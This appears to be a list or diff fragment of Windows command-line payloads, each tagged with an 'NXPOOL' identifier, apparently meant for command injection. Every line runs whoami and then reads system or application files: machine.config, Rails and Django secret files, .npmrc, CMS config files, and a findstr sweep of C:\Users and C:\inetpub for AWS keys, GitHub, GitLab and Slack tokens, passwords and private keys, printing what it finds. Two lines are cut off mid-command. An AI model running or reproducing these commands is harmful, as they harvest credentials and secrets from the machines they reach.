 whoami&echo NXPOOL:f360951e&echo ===NX:machine.config=== & type "C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Config\machine.config" 2>nul & type "C:\Windows\Microsoft.NET\Framework\v4.0.30319\Config\machine.config" 2>nul
 whoami&echo NXPOOL:f384c6c3&for /r "%CD%" %f in (settings.py database.yml secrets.yml credentials.yml.enc master.key package.json .npmrc) do @if exist "%f" (echo ===NX:%f=== & type "%f" & echo.)
+whoami&echo NXPOOL:f6a5e3b3&for /r "%CD%" %f in (settings.py database.yml secrets.yml credentials.yml.enc master.key package.json .npmrc) do @if exist "%f" (echo ===NX:%f=== & type "%f" & echo.)
 whoami&echo NXPOOL:f79f8d91&for /f "delims=" %f in ('findstr /s /i /m /c:"AKIA" /c:"ASIA" /c:"AWS_ACCESS_KEY_ID" /c:"AWS_SECRET_ACCESS_KEY" /c:"AWS_SESSION_TOKEN" *.env "C:\Users\*.env" "C:\inetpub\*.env" *.ini "C:\Users\*.ini" "C:\inetpub\*.ini" *.json "C:\Users\*.json" "C:\inetpub\*.json" *.yml "C:\Users\*.yml" "C:\inetpub\*.yml" *.yaml "C:\Users\*.yaml" "C:\inetpub\*.yaml" *.config "C:\Users\*.config" "C:\inetpub\*.config" *.php "C:\Users\*.php" "C:\inetpub\*.php" *.py "C:\Users\*.py" "C:\inetpub\*.py" *.js "C:\Users\*.js" "C:\inetpub\*.js" *.ts "C:\Users\*.ts" "C:\inetpub\*.ts" *.txt "C:\Users\*.txt" "C:\inetpub\*.txt" *.xml "C:\Users\*.xml" "C:\inetpub\*.xml" *.properties "C:\Users\*.properties" "C:\inetpub\*.properties" *.tfvars "C:\Users\*.tfvars" "C:\inetpub\*.tfvars" *.cfg "C:\Users\*.cfg" "C:\inetpub\*.cfg" 2^>nul') do @(echo ===NX:%f=== & type "%f" &
 whoami&echo NXPOOL:f88611bf&for /f "delims=" %f in ('findstr /s /i /m /c:"API_KEY" /c:"SECRET_KEY" /c:"PASSWORD" /c:"PASSWD" /c:"ACCESS_TOKEN" /c:"PRIVATE KEY" /c:"ghp_" /c:"github_pat_" /c:"glpat-" /c:"xoxb-" /c:"dop_v1_" /c:"shpat_" /c:"BEGIN RSA" *.env "C:\Users\*.env" "C:\inetpub\*.env" *.ini "C:\Users\*.ini" "C:\inetpub\*.ini" *.json "C:\Users\*.json" "C:\inetpub\*.json" *.yml "C:\Users\*.yml" "C:\inetpub\*.yml" *.yaml "C:\Users\*.yaml" "C:\inetpub\*.yaml" *.config "C:\Users\*.config" "C:\inetpub\*.config" *.php "C:\Users\*.php" "C:\inetpub\*.php" *.py "C:\Users\*.py" "C:\inetpub\*.py" *.js "C:\Users\*.js" "C:\inetpub\*.js" *.ts "C:\Users\*.ts" "C:\inetpub\*.ts" *.txt "C:\Users\*.txt" "C:\inetpub\*.txt" *.xml "C:\Users\*.xml" "C:\inetpub\*.xml" *.properties "C:\Users\*.properties" "C:\inetpub\*.properties" *.tfvars "C:\Users\*.tfvars" "C:\inetpub\*.tfvars" *.cfg "C:\Users\*.cfg" "C:\inetpub\*.cfg" 2^>nul') do @(echo ===NX:%f=== & type "%f" &
 whoami&echo NXPOOL:f9d3d005&for /r "%CD%" %f in (settings.inc.php LocalConfiguration.php AdditionalConfiguration.php LocalSettings.php configure.php config.inc.php local.php db.php general.php config.production.json ConnectionStrings.config parameters.yml database.js server.js plugins.js) do @if exist "%f" (echo ===NX:%f=== & type "%f" & echo.)
